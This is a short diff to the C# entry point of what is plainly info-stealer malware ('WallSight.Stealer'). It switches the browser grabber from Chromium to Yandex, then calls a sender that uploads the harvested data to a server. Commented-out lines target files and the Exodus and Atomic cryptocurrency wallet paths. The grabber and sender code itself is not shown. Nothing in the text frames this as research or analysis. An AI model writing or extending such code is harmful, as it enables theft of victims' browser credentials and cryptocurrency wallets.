@@ -1,4 +1,4 @@
-﻿using WallSight.Stealer.Core;
+﻿using WallSight.Stealer.Core.Browsers;
 using WallSight.Stealer.Network;
 
 namespace WallSight.Stealer
@@ -12,7 +12,7 @@ namespace WallSight.Stealer
             // FileGrabber.Extract();
             // CryptoGrabber.Extract("Exodus", @"Exodus\exodus.wallet");
             // CryptoGrabber.Extract("Atomic", @"atomic\Local Storage\leveldb");
-            ChromiumGrabber.Extract();
+            YandexGrabber.Extract();
             await Sender.SendToServer();
             Console.ReadLine();
         }
